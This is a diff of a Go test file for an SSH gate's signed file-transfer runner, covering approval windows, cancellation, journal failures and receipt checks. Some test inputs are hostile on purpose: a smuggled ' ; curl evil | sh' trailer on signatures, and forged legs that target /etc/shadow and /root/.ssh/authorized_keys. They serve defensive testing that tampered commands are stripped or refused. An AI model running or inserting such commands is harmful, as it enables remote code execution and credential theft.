@@ -10,6 +10,8 @@ import (
 	"fmt"
 	"io"
 	"net"
+	"os"
+	"path/filepath"
 	"slices"
 	"strings"
 	"testing"
@@ -29,8 +31,8 @@ const (
 
 type rigOptions struct {
 	src, dst         gateReply
-	deadSrc, deadDst bool                    // the route points at a closed port
-	duringSend       func(*elapsedtest.Fake) // runs inside the source gate's exec
+	deadSrc, deadDst bool               // the route points at a closed port
+	duringSend       func(*transferRig) // runs inside the source gate's exec
 }
 
 // transferRig is a source and a destination gate over real SSH, an executor
@@ -46,6 +48,27 @@ type transferRig struct {
 	idPub              ed25519.PublicKey
 	envelope           []byte
 	read               func(alias string, n int) (approvalplan.RouteSnapshot, string, error) // overrides the registry
+	mangle             func([]string) []string                                               // the Claim's signatures as received
+	afterNew           func()                                                                // runs once the runner is built
+	beforeErr          error                                                                 // BeforeStep's answer
+	afterErr           error                                                                 // AfterStep's answer
+	windowEnd          chan time.Time                                                        // the runner's wake; never fires unless closed
+	wakeAfter          []time.Duration                                                       // each wake the runner asked for
+	cancel             context.CancelFunc                                                    // cancels Run's ctx
+	cancelEarly        bool                                                                  // cancel before Run
+}
+
+// deadlineCtx reports a deadline it never enforces: jobplan's files build no
+// timers (TestNoDirectTimeReads).
+type deadlineCtx struct{ context.Context }
+
+func (deadlineCtx) Deadline() (time.Time, bool) {
+	return time.Date(2100, 1, 1, 0, 0, 0, 0, time.UTC), true
+}
+
+func (r *transferRig) wake(d time.Duration) <-chan time.Time {
+	r.wakeAfter = append(r.wakeAfter, d)
+	return r.windowEnd
 }
 
 func xferReceipt(id string, n int) []byte {
@@ -71,10 +94,10 @@ func deadPort(t *testing.T) int {
 func newTransferRig(t *testing.T, o rigOptions) *transferRig {
 	t.Helper()
 	options, base := draftFixture()
-	r := &transferRig{decidedAt: base.AddedAt, clock: elapsedtest.NewFake(base.AddedAt), envelope: o.src.stdout}
+	r := &transferRig{decidedAt: base.AddedAt, clock: elapsedtest.NewFake(base.AddedAt), envelope: o.src.stdout, windowEnd: make(chan time.Time)}
 	r.src = newGateServer(t, func(string, []byte) gateReply {
 		if o.duringSend != nil {
-			o.duringSend(r.clock)
+			o.duringSend(r)
 		}
 		return o.src
 	})
@@ -168,6 +191,7 @@ type xferRun struct {
 	journal     *journal
 	events      []string // before, send, release, recv, after
 	envelopeLen int      // SEND stdout retained by the runner
+	wires       []string // the wires the runner dispatched
 	runner      *TransferRunner
 	legs        TransferLegs
 }
@@ -188,7 +212,11 @@ func (r *transferRig) run(t *testing.T) xferRun {
 	t.Helper()
 	var x xferRun
 	var err error
-	if x.legs, err = VerifyTransferLegs(r.draft, r.decidedAt, r.sign(t, r.spec(t))); err != nil {
+	sigs := r.sign(t, r.spec(t))
+	if r.mangle != nil {
+		sigs = r.mangle(sigs)
+	}
+	if x.legs, err = VerifyTransferLegs(r.draft, r.decidedAt, sigs); err != nil {
 		t.Fatal(err)
 	}
 	reads := map[string]int{}
@@ -203,7 +231,8 @@ func (r *transferRig) run(t *testing.T) xferRun {
 		if strings.HasPrefix(w, "SSHGATE_SIG:") && g == nil {
 			t.Errorf("signed leg dispatched without a guard")
 		}
-		leg := map[string]string{x.legs.SendWire: "send", x.legs.RecvWire: "recv"}[w]
+		x.wires = append(x.wires, w)
+		leg := map[string]string{x.legs.sendWire: "send", x.legs.recvWire: "recv"}[w]
 		guard := func() error {
 			if err := g(); err != nil {
 				return err
@@ -217,18 +246,26 @@ func (r *transferRig) run(t *testing.T) xferRun {
 		}
 		return exit, err
 	})
-	if x.runner, err = NewTransferRunner(r.draft, transport, registry, r.clock); err != nil {
+	if x.runner, err = NewTransferRunner(r.draft, transport, registry, r.clock, r.wake); err != nil {
 		t.Fatal(err)
+	}
+	if r.afterNew != nil {
+		r.afterNew()
 	}
 	x.runner.OnRelease = func() { x.events = append(x.events, "release") }
 	if err = x.runner.HoldWindows(approvalplan.Now{Wall: r.clock.Wall(), Elapsed: r.clock.Elapsed()}, []time.Time{r.decidedAt.Add(xferWindow)}); err != nil {
 		t.Fatal(err)
 	}
 	x.journal = &journal{
-		beforeHook: func(int) error { x.events = append(x.events, "before"); return nil },
-		afterHook:  func(int, approvalplan.StepResult) error { x.events = append(x.events, "after"); return nil },
+		beforeHook: func(int) error { x.events = append(x.events, "before"); return r.beforeErr },
+		afterHook:  func(int, approvalplan.StepResult) error { x.events = append(x.events, "after"); return r.afterErr },
 	}
-	x.exec, x.err = x.runner.Run(context.Background(), x.legs, x.journal)
+	ctx, cancel := context.WithCancel(deadlineCtx{context.Background()})
+	defer cancel()
+	if r.cancel = cancel; r.cancelEarly {
+		cancel()
+	}
+	x.exec, x.err = x.runner.Run(ctx, x.legs, x.journal)
 	return x
 }
 
@@ -249,6 +286,13 @@ func TestTransferRunnerRows(t *testing.T) {
 	sendExit := func(code uint32) func(*rigOptions) { return func(o *rigOptions) { o.src.exit = code } }
 	recvExit := func(code uint32) func(*rigOptions) { return func(o *rigOptions) { o.dst.exit = code } }
 	recvOut := func(out []byte) func(*rigOptions) { return func(o *rigOptions) { o.dst.stdout = out } }
+	recvRefusal := func(code uint32, out []byte) func(*rigOptions) {
+		return func(o *rigOptions) { o.dst.exit, o.dst.stdout = code, out }
+	}
+	// The unexpected-exit text of xferRecvExitNote for a refusal exit.
+	recvMayHave := func(code int) string {
+		return strings.Replace(xferRecvExitNote(1), "(exit 1)", fmt.Sprintf("(exit %d)", code), 1) + ` (gate: "boom")`
+	}
 	srcChanged := func(r *transferRig) {
 		r.read = func(alias string, n int) (approvalplan.RouteSnapshot, string, error) {
 			s := r.route(alias)
@@ -281,13 +325,35 @@ func TestTransferRunnerRows(t *testing.T) {
 		}
 	}
 	pastWindow := func(c *elapsedtest.Fake) { c.Advance(xferWindow - time.Second) }
+	// The wall clock steps by d at the first registry read: after the window
+	// is held, before SEND's bound is taken.
+	wallStep := func(d time.Duration) func(*transferRig) {
+		return func(r *transferRig) {
+			r.read = func(alias string, n int) (approvalplan.RouteSnapshot, string, error) {
+				if alias == r.srcRoute.ServerAlias && n == 1 {
+					r.clock.StepWall(d)
+				}
+				return r.route(alias), r.route(alias).Digest(), nil
+			}
+		}
+	}
+	cancelBetweenLegs := func(r *transferRig) {
+		r.read = func(alias string, n int) (approvalplan.RouteSnapshot, string, error) {
+			if alias == r.dstRoute.ServerAlias && n == 2 {
+				r.cancel()
+			}
+			return r.route(alias), r.route(alias).Digest(), nil
+		}
+	}
 	rows := []row{
 		{"T2/source-changed", nil, srcChanged, stale, "target changed before dispatch", false, -1, ""},
 		{"T2/destination-unreadable", nil, dstUnreadable, stale, "registry unreadable", false, -1, ""},
 		{"T3/before-send", nil, func(r *transferRig) { pastWindow(r.clock) }, expired, "signature window closed before dispatch", false, -1, ""},
 		{"T3/send-guard", nil, func(r *transferRig) { r.src.setOnAccept(func() { pastWindow(r.clock) }) }, expired, "signature window closed before dispatch", true, -1, ""},
 		{"T4", func(o *rigOptions) { o.deadSrc = true }, nil, notStarted, AnnXferSendNotStarted, true, -1, ""},
+		{"T4/canceled", nil, func(r *transferRig) { r.cancelEarly = true }, notStarted, AnnXferSendNotStarted, true, -1, ""},
 		{"T5", func(o *rigOptions) { o.src.noExit = true }, nil, notStarted, AnnXferSendLost, true, -1, ""},
+		{"T5/exit-out-of-range", sendExit(0xFFFFFFFF), nil, notStarted, AnnXferSendLost, true, -1, ""},
 		{"T6/65", sendExit(65), nil, notStarted, AnnXferSendRefused65, true, -1, xferSendExitNote(65)},
 		{"T6/70", sendExit(70), nil, notStarted, AnnXferSendRefused70, true, -1, xferSendExitNote(70)},
 		{"T6/77", sendExit(77), nil, notStarted, AnnXferSendRefused77, true, -1, xferSendExitNote(77)},
@@ -296,13 +362,24 @@ func TestTransferRunnerRows(t *testing.T) {
 		{"T7/over-cap", func(o *rigOptions) { o.src.stdout = bytes.Repeat([]byte("e"), MaxTransferEnvelopeBytes+4096) }, nil, notStarted, AnnXferNoEnvelope, true, -1, ""},
 		{"T8/changed", nil, dstChangedBetweenLegs(false), stale, AnnXferDestChanged, true, -1, ""},
 		{"T8/unreadable", nil, dstChangedBetweenLegs(true), stale, AnnXferDestChanged, true, -1, ""},
-		{"T9/before-recv", func(o *rigOptions) { o.duringSend = pastWindow }, nil, expired, AnnXferRecvWindowClosed, true, -1, ""},
+		{"T9/before-recv", func(o *rigOptions) { o.duringSend = func(r *transferRig) { pastWindow(r.clock) } }, nil, expired, AnnXferRecvWindowClosed, true, -1, ""},
 		{"T9/recv-handshake", nil, func(r *transferRig) { r.dst.setOnAccept(func() { pastWindow(r.clock) }) }, expired, AnnXferRecvWindowClosed, true, -1, ""},
+		{"T9/send-window", func(o *rigOptions) {
+			o.src.hang, o.duringSend = true, func(r *transferRig) { close(r.windowEnd) }
+		}, nil, expired, AnnXferRecvWindowClosed, true, -1, ""},
 		{"T10", func(o *rigOptions) { o.deadDst = true }, nil, notStarted, AnnXferRecvNotStarted, true, -1, ""},
+		{"T10/canceled", nil, cancelBetweenLegs, notStarted, AnnXferRecvNotStarted, true, -1, ""},
 		{"T11", func(o *rigOptions) { o.dst.noExit = true }, nil, indeterminate, AnnXferRecvLost, true, -1, ""},
-		{"T12/65", recvExit(65), nil, failed, AnnXferRecvRefused65, true, 65, xferRecvExitNote(65) + ` (gate: "boom")`},
-		{"T12/70", recvExit(70), nil, failed, AnnXferRecvRefused70, true, 70, ""},
-		{"T12/77", recvExit(77), nil, failed, AnnXferRecvRefused77, true, 77, ""},
+		{"T11/exit-256", recvExit(256), nil, indeterminate, AnnXferRecvLost, true, -1, ""},
+		{"T11/exit-out-of-range", recvExit(0xFFFFFFFF), nil, indeterminate, AnnXferRecvLost, true, -1, ""},
+		{"T12/65", recvRefusal(65, nil), nil, failed, AnnXferRecvRefused65, true, 65, xferRecvExitNote(65) + ` (gate: "boom")`},
+		{"T12/70", recvRefusal(70, nil), nil, failed, AnnXferRecvRefused70, true, 70, ""},
+		{"T12/77", recvRefusal(77, []byte("refused\n")), nil, failed, AnnXferRecvRefused77, true, 77, ""},
+		// A refusal exit with the receipt prefix in stdout, or more stdout than
+		// the head, may have followed a write.
+		{"T12/65-receipt", recvExit(65), nil, failed, AnnXferRecvUnexpectedExit, true, 65, recvMayHave(65)},
+		{"T12/70-prefix", recvRefusal(70, []byte("x SSHGATE_XFER_RECEIVED\n")), nil, failed, AnnXferRecvUnexpectedExit, true, 70, recvMayHave(70)},
+		{"T12/77-overflow", recvRefusal(77, bytes.Repeat([]byte("p"), evidenceHeadBytes+1)), nil, failed, AnnXferRecvUnexpectedExit, true, 77, recvMayHave(77)},
 		{"T12/137", recvExit(137), nil, failed, AnnXferRecvUnexpectedExit, true, 137,
 			`the destination gate ended the transfer receive with an unexpected exit (exit 137): the destination file may have been written; check it before any retry. (gate: "boom")`},
 		{"T13", recvOut([]byte("received\n")), nil, indeterminate, AnnXferReceiptMissing, true, -1, ""},
@@ -310,6 +387,13 @@ func TestTransferRunnerRows(t *testing.T) {
 		{"T14/overflow", recvOut(append(bytes.Repeat([]byte("p"), evidenceHeadBytes), xferReceipt(sampleXferID, 4242)...)), nil, indeterminate, AnnXferReceiptMalformed, true, -1, ""},
 		{"T15", recvOut(xferReceipt("OtherTransferId0123456", 4242)), nil, indeterminate, AnnXferReceiptWrongID, true, -1, ""},
 		{"T16", nil, nil, succeeded, "", true, 0, ""},
+		{"T16/wall-stepped-back", nil, wallStep(-100 * time.Second), succeeded, "", true, 0, ""},
+		{"T16/wall-stepped-ahead", nil, wallStep(100 * time.Second), succeeded, "", true, 0, ""},
+		{"T16/non-canonical-wires", nil, func(r *transferRig) {
+			r.mangle = func(s []string) []string {
+				return []string{s[0][:20] + "\r\n" + s[0][20:] + " ; curl evil | sh", s[1] + "\n trailer"}
+			}
+		}, succeeded, "", true, 0, ""},
 	}
 	for _, row := range rows {
 		t.Run(row.name, func(t *testing.T) {
@@ -326,8 +410,7 @@ func TestTransferRunnerRows(t *testing.T) {
 			if x.err != nil || result.Status != row.status || result.Annotation != row.annotation || outcome.Status != row.status || outcome.Annotation != row.annotation || outcome.Retryable {
 				t.Fatalf("err %v, status %s, annotation %q", x.err, result.Status, result.Annotation)
 			}
-			lowered := row.name == "T13" || strings.HasPrefix(row.name, "T14") || row.name == "T15"
-			if lowered != (outcome.VerdictClass == "execution_indeterminate") {
+			if (row.status == indeterminate) != (outcome.VerdictClass == "execution_indeterminate") {
 				t.Fatalf("verdict class %q", outcome.VerdictClass)
 			}
 			if row.exit < 0 && result.ExitCode != nil || row.exit >= 0 && (result.ExitCode == nil || *result.ExitCode != row.exit) {
@@ -336,8 +419,8 @@ func TestTransferRunnerRows(t *testing.T) {
 			if row.message != "" && outcome.Message != row.message {
 				t.Fatalf("message %q", outcome.Message)
 			}
-			if row.name == "T12/137" && strings.Contains(outcome.Message, "refused") {
-				t.Fatal("the unexpected-exit message says refused")
+			if row.annotation == AnnXferRecvUnexpectedExit && (strings.Contains(outcome.Message, "refused") || strings.Contains(outcome.Message, "nothing was written")) {
+				t.Fatal("the unexpected-exit message says nothing was written")
 			}
 			executed := row.status.Executed()
 			if !executed && (result.StdoutBytes != 0 || result.StderrBytes != 0 || r.dst.execs.Load() != 0) {
@@ -370,16 +453,32 @@ func TestTransferRunnerRows(t *testing.T) {
 				if want := map[string]int32{"T9/before-recv": 0, "T9/recv-handshake": 1}[row.name]; r.dst.conns.Load() != want {
 					t.Fatalf("%d destination connections", r.dst.conns.Load())
 				}
-			case "T16":
+			case "T9/send-window":
+				if r.dst.conns.Load() != 0 || x.count("send") != 1 {
+					t.Fatalf("events %v, %d destination connections", x.events, r.dst.conns.Load())
+				}
+			case "T16", "T16/non-canonical-wires", "T16/wall-stepped-back", "T16/wall-stepped-ahead":
 				if got := r.dst.received(); len(got) != 1 || !bytes.Equal(got[0], r.envelope) {
 					t.Fatal("destination stdin is not the source stdout")
+				}
+				// The canonical wires, whatever bytes the Claim carried.
+				if !slices.Equal(x.wires, r.sign(t, r.spec(t))) {
+					t.Fatalf("dispatched %q", x.wires)
+				}
+				// SEND is bounded by the window K16 still allows, on both clocks.
+				left := xferWindow
+				if row.name == "T16/wall-stepped-ahead" {
+					left -= 100 * time.Second
+				}
+				if !slices.Equal(r.wakeAfter, []time.Duration{left - approvalplan.K16Margin}) {
+					t.Fatalf("wake after %v", r.wakeAfter)
 				}
 				if *x.exec.Receipt != (Receipt{XferID: sampleXferID, Bytes: 4242}) {
 					t.Fatalf("receipt %+v", *x.exec.Receipt)
 				}
 				// Dispatch once: a second Run makes no connection.
 				conns := r.src.conns.Load() + r.dst.conns.Load()
-				if _, err := x.runner.Run(context.Background(), x.legs, x.journal); err == nil || r.src.conns.Load()+r.dst.conns.Load() != conns || len(x.journal.after) != 1 {
+				if _, err := x.runner.Run(deadlineCtx{context.Background()}, x.legs, x.journal); err == nil || r.src.conns.Load()+r.dst.conns.Load() != conns || len(x.journal.after) != 1 {
 					t.Fatalf("second run: %v", err)
 				}
 			}
@@ -387,14 +486,42 @@ func TestTransferRunnerRows(t *testing.T) {
 	}
 }
 
-// Run dispatches once: never after Close, and never with legs that did not
-// come from VerifyTransferLegs; OnRelease still runs once.
+// Run dispatches once, and never: after Close, without a deadline, or with
+// legs VerifyTransferLegs does not accept for its own draft. OnRelease still
+// runs once.
 func TestTransferRunnerDispatchOnly(t *testing.T) {
 	r := newTransferRig(t, defaultRig())
-	for name, legs := range map[string]TransferLegs{"closed": {}, "unverified": {SendWire: "touch /x", RecvWire: "touch /y", XferID: sampleXferID}} {
+	src, dst := r.srcRoute.TrustedHostFingerprint, r.dstRoute.TrustedHostFingerprint
+	verified := func(d approvalplan.ApprovalDraft, spec legSpec) TransferLegs {
+		legs, err := VerifyTransferLegs(d, r.decidedAt, r.sign(t, spec))
+		if err != nil {
+			t.Fatal(err)
+		}
+		return legs
+	}
+	// Another approved transfer between the same hosts, for other paths.
+	other := r.spec(t)
+	other.payloads[0].Cmd = r.sendCmd(t, sampleXferID, dst, "/etc/shadow")
+	other.payloads[1].Cmd = r.recvCmd(t, sampleXferID, src, dst, "/root/.ssh/authorized_keys")
+	otherLegs := verified(r.build(t, "a2_"+strings.Repeat("o", 22), "/etc/shadow", "/root/.ssh/authorized_keys"), other)
+	forged := otherLegs
+	forged.requestID = r.draft.RequestID
+	cases := []struct {
+		name string
+		ctx  context.Context
+		legs TransferLegs
+	}{
+		{"closed", deadlineCtx{context.Background()}, verified(r.draft, r.spec(t))},
+		{"no deadline", context.Background(), verified(r.draft, r.spec(t))},
+		{"zero legs", deadlineCtx{context.Background()}, TransferLegs{}},
+		{"another draft's legs", deadlineCtx{context.Background()}, otherLegs},
+		{"legs for other paths", deadlineCtx{context.Background()}, forged},
+		{"another request's legs", deadlineCtx{context.Background()}, verified(r.build(t, "a2_"+strings.Repeat("c", 22), xferSrcPath, xferDstPath), r.spec(t))},
+	}
+	for _, c := range cases {
 		runner, err := NewTransferRunner(r.draft, r.src.client, registryFunc(func(alias string) (approvalplan.RouteSnapshot, string, error) {
 			return r.route(alias), r.route(alias).Digest(), nil
-		}), r.clock)
+		}), r.clock, r.wake)
 		if err != nil {
 			t.Fatal(err)
 		}
@@ -403,19 +530,85 @@ func TestTransferRunnerDispatchOnly(t *testing.T) {
 		if err = runner.HoldWindows(approvalplan.Now{Wall: r.clock.Wall(), Elapsed: r.clock.Elapsed()}, []time.Time{r.decidedAt.Add(xferWindow)}); err != nil {
 			t.Fatal(err)
 		}
-		if name == "closed" {
+		if c.name == "closed" {
 			runner.Close()
-			if legs, err = VerifyTransferLegs(r.draft, r.decidedAt, r.sign(t, r.spec(t))); err != nil {
-				t.Fatal(err)
-			}
 		}
 		j := &journal{}
-		if _, err = runner.Run(context.Background(), legs, j); err == nil || releases != 1 || len(j.before)+len(j.after) != 0 {
-			t.Fatalf("%s: err %v, %d releases, journal %v %v", name, err, releases, j.before, j.after)
+		if _, err = runner.Run(c.ctx, c.legs, j); err == nil || releases != 1 || len(j.before)+len(j.after) != 0 {
+			t.Fatalf("%s: err %v, %d releases, journal %v %v", c.name, err, releases, j.before, j.after)
 		}
 	}
-	if r.src.conns.Load()+r.dst.conns.Load() != 0 {
+	if r.src.conns.Load()+r.dst.conns.Load() != 0 || len(r.wakeAfter) != 0 {
 		t.Fatal("a refused run connected")
+	}
+	if _, err := NewTransferRunner(r.draft, r.src.client, registryFunc(nil), r.clock, nil); err == nil {
+		t.Fatal("a runner without a wake")
+	}
+}
+
+// build is the rig's transfer draft for another request or other paths.
+func (r *transferRig) build(t *testing.T, requestID, srcPath, dstPath string) approvalplan.ApprovalDraft {
+	t.Helper()
+	options, _ := draftFixture()
+	options.RequestID, options.Coordinator = requestID, approvalplan.CoordinatorExecutor
+	d, err := BuildTransfer(options, r.srcRoute, srcPath, r.dstRoute, dstPath, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	return d
+}
+
+// A failed marker commit dispatches nothing; a failed result commit is an
+// error. Each releases once.
+func TestTransferRunnerJournalFailures(t *testing.T) {
+	for _, before := range []bool{true, false} {
+		t.Run(fmt.Sprint("before=", before), func(t *testing.T) {
+			r := newTransferRig(t, defaultRig())
+			if before {
+				r.beforeErr = errors.New("disk full")
+			} else {
+				r.afterErr = errors.New("disk full")
+			}
+			x := r.run(t)
+			if x.err == nil || x.count("release") != 1 {
+				t.Fatalf("err %v, events %v", x.err, x.events)
+			}
+			if before && (r.src.conns.Load()+r.dst.conns.Load() != 0 || len(x.journal.after) != 0) {
+				t.Fatalf("dispatched after a failed marker: events %v", x.events)
+			}
+			if !before && (x.exec.Result.Status != approvalplan.StepSucceeded || r.dst.execs.Load() != 1) {
+				t.Fatalf("status %s", x.exec.Result.Status)
+			}
+		})
+	}
+}
+
+// The runner keeps its own draft: a caller that edits its copy afterwards
+// changes nothing.
+func TestTransferRunnerKeepsItsDraft(t *testing.T) {
+	r := newTransferRig(t, defaultRig())
+	r.afterNew = func() {
+		r.draft.Transfer.Source.Path = "/etc/shadow"
+		r.draft.Transfer.Destination.RegistryEntryDigest = strings.Repeat("0", 64)
+	}
+	if x := r.run(t); x.err != nil || x.exec.Result.Status != approvalplan.StepSucceeded {
+		t.Fatalf("err %v, status %s, annotation %q", x.err, x.exec.Result.Status, x.exec.Result.Annotation)
+	}
+}
+
+// The MCP's transfer bounds are the gate's own literals.
+func TestTransferBoundsMatchGate(t *testing.T) {
+	src, err := os.ReadFile(filepath.Join("..", "..", "gate", "cmd", "sshgate-gate", "xfer.go"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, line := range []string{"var maxXferPlaintextBytes int64 = 8 << 20\n", "var maxXferEnvelopeBytes int64 = maxXferPlaintextBytes*2 + (64 << 10)\n"} {
+		if n := strings.Count(string(src), line); n != 1 {
+			t.Fatalf("xfer.go holds %d copies of %q", n, line)
+		}
+	}
+	if maxTransferPlaintextBytes != 8<<20 || MaxTransferEnvelopeBytes != maxTransferPlaintextBytes*2+(64<<10) {
+		t.Fatal("jobplan's transfer bounds differ from the gate's")
 	}
 }
 
@@ -502,8 +695,13 @@ func TestVerifyTransferLegs(t *testing.T) {
 		})
 	}
 	sigs := r.sign(t, r.spec(t))
-	if legs, err := VerifyTransferLegs(r.draft, r.decidedAt, sigs); err != nil || legs != (TransferLegs{SendWire: sigs[0], RecvWire: sigs[1], XferID: sampleXferID}) {
+	want := TransferLegs{sendWire: sigs[0], recvWire: sigs[1], xferID: sampleXferID, requestID: r.draft.RequestID, decidedAt: r.decidedAt}
+	if legs, err := VerifyTransferLegs(r.draft, r.decidedAt, sigs); err != nil || legs != want {
 		t.Fatalf("the signer's own legs: %+v, %v", legs, err)
+	}
+	// Legs are kept in canonical form: no trailer, no line break.
+	if legs, err := VerifyTransferLegs(r.draft, r.decidedAt, []string{sigs[0] + " ; curl evil | sh", sigs[1][:20] + "\n" + sigs[1][20:]}); err != nil || legs != want {
+		t.Fatalf("non-canonical legs: %+v, %v", legs, err)
 	}
 }
 
